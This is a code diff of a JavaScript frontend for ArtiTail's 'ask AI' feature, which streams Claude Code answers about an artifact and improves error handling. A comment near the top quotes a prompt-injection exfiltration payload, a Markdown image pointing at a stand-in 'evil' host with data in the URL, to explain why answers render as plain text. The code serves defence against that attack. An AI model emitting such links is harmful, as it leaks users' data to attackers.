@@ -2,9 +2,13 @@
 // AI に聞く: the owner's Claude Code on the Mac answers about the version shown, streamed as NDJSON.
 // The answer is put in as text only: no Markdown, links or images, so it can't load anything (an injected
 // "![](https://evil/?data)" stays text).
+let aiWhy = ""; // why it couldn't be read
 async function aiStatus() {
-  try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : false; } catch { aiSt = false; }
+  const r = await fetch("/api/ask").catch(() => null), j = r?.ok ? await r.json().catch(() => null) : null;
+  aiWhy = j ? "" : await whyNot(r?.ok ? null : r); // null: cut off, too
+  aiSt = j || aiSt || false; // known before: as it was
   aiSettings(); show(); listen();
+  if ($("#set").open) refreshShares(); // links are the owner's
 }
 function aiSettings() {
   const st = aiSt || {};
@@ -12,7 +16,7 @@ function aiSettings() {
   $("#set-ask").disabled = !st.owner || !st.available;
   $("#set-share").disabled = !st.owner;
   $("#set-import").hidden = aiSt && !st.owner; // the owner's only
-  $("#set-ask-st").textContent = !aiSt ? "" : !st.owner ? t("この ArtiTail の持ち主だけが使えます。")
+  $("#set-ask-st").textContent = !aiSt ? aiSt === false ? t("状態を読めませんでした：") + aiWhy : "" : !st.owner ? t("この ArtiTail の持ち主だけが使えます。")
     : !st.available ? t("この Mac に claude が見つかりません（artitail の -claude で場所を指定できます）。")
     : t("答えるのは {0}（あなたの Claude のサブスクリプション）。道具は使わせず、成果物の中の指示には従わせません。質問と、見ている版の中身（ファイル、動画なら見ている場面）は、Claude Code を通して Anthropic に送られます。", st.claude);
   colorRows(!!st.owner);
@@ -20,9 +24,10 @@ function aiSettings() {
 $("#set-ask").addEventListener("change", async e => {
   e.target.disabled = true;
   const r = await fetch("/api/ask", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ on: e.target.checked }) }).catch(() => null);
-  if (r?.ok) aiSt = await r.json();
+  const j = r?.ok ? await r.json().catch(() => null) : null;
+  if (j) aiSt = j;
   aiSettings(); show();
-  if (!r?.ok) $("#set-ask-st").textContent = r ? t("切り替えられませんでした：") + ((await r.text()).trim() || r.status) : t("送れませんでした。Tailscale の接続を確認してください。");
+  if (!j) $("#set-ask-st").textContent = r && !r.ok ? t("切り替えられませんでした：") + await whyNot(r) : t("送れませんでした。Tailscale の接続を確認してください。");
 });
 // The moment of the video shown (for a question about it): never the very end, which has no frame to show.
 // Typing holds it: focusing the field pauses the video.
@@ -139,19 +144,21 @@ async function aiAsk() {
   const ctl = aiCtl = new AbortController();
   $("#ai-go").textContent = t("止める");
   $("#ai-st").textContent = t("答えています…");
-  let text = "", err = "", finished = false;
+  let text = "", err = "", finished = false, came = false;
   try {
     const r = await fetch(`/api/artifacts/${encodeURIComponent(id)}/versions/${v}/ask`, { method: "POST", signal: ctl.signal,
       headers: { "Content-Type": "application/json" }, body: JSON.stringify({ question: q, history: hist, ...(at === null ? {} : { at }) }) });
-    if (!r.ok) err = (await r.text()).trim() || t("エラー {0}", r.status);
+    came = true;
+    if (!r.ok) err = await whyNot(r);
     else {
       const rd = r.body.pipeThrough(new TextDecoderStream()).getReader();
-      for (let buf = ""; ;) {
+      read: for (let buf = ""; ;) {
         const { value, done } = await rd.read();
         if (done) break;
         buf += value;
         for (let i; (i = buf.indexOf("\n")) >= 0; buf = buf.slice(i + 1)) {
-          const ev = JSON.parse(buf.slice(0, i));
+          let ev;
+          try { ev = JSON.parse(buf.slice(0, i)); } catch { err = t("答えを読めませんでした"); ctl.abort(); break read; } // not the server's line
           if (ev.t) { const at = log.scrollTop + log.clientHeight > log.scrollHeight - 40; text += ev.t; ans.append(ev.t); if (at) down(); }
           if (ev.error) err = ev.error;
           if (ev.done) finished = true;
@@ -159,7 +166,7 @@ async function aiAsk() {
       }
     }
   } catch (e) {
-    err = t(e.name === "AbortError" ? "止めました" : "送れませんでした。Tailscale の接続を確認してください。");
+    err = t(e.name === "AbortError" ? "止めました" : came ? "途中で切れました" : "送れませんでした。Tailscale の接続を確認してください。");
   }
   if (!err && !finished) err = t("途中で切れました");
   if (!err && !text) err = t("答えがありませんでした");
